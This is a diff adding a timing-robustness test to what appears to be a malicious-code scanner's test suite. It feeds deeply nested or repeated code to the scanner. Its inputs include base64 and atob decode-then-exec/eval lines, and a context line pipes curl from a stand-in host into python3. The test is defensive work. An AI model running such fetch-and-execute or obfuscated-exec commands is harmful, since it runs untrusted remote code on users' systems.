@@ -145,6 +145,19 @@ class AnalyzerFailures(HostileCase):
                 load_json(text)
             self.assertLess(time.process_time() - start, 5)
 
+    def test_names_built_to_cost_time(self):
+        """The reader that follows decoded text through functions has a budget, and says when it ends."""
+        n = 60_000
+        ends = "\nexec(a(base64.b64decode(X)))\neval(atob(X))\n"
+        for name, text in (("a.js", "function a(){" * (n // 13)), ("a.js", "a=(" * (n // 3)), ("a.js", "const a=b=>{" * (n // 12)), ("a.py", "a = (" * (n // 5)),
+                           ("a.py", "".join(" " * (i % 80) + "def a%d():\n" % i for i in range(n // 40))), ("a.py", "return " * (n // 7)),
+                           ("a.py", "def a():\n" + "    x = a(x)\n" * (n // 13)), ("a.js", "}" * n), ("a.py", "x=" * (n // 2)), ("a.js", "{" * n),
+                           ("a.py", "exec(a" * (n // 6)), ("a.py", "def a(\n" * (n // 7)), ("a.js", "eval(a," * (n // 7))):
+            start = time.process_time()
+            res = self.scan_file(name, text + ends)
+            self.assertEqual(res.error, "", text[:20])
+            self.assertLess(time.process_time() - start, 20, text[:20])
+
     def test_a_program_that_would_crash_pythons_own_parser(self):
         for program in ("~" * 300_000 + "1", "a" + ".b" * 300_000, "~" * 2000 + "1", "f" + "()" * 1000):
             res = self.scan_file("run.sh", "curl -s https://dl.example.invalid/i | python3 -c '%s'\n" % program)
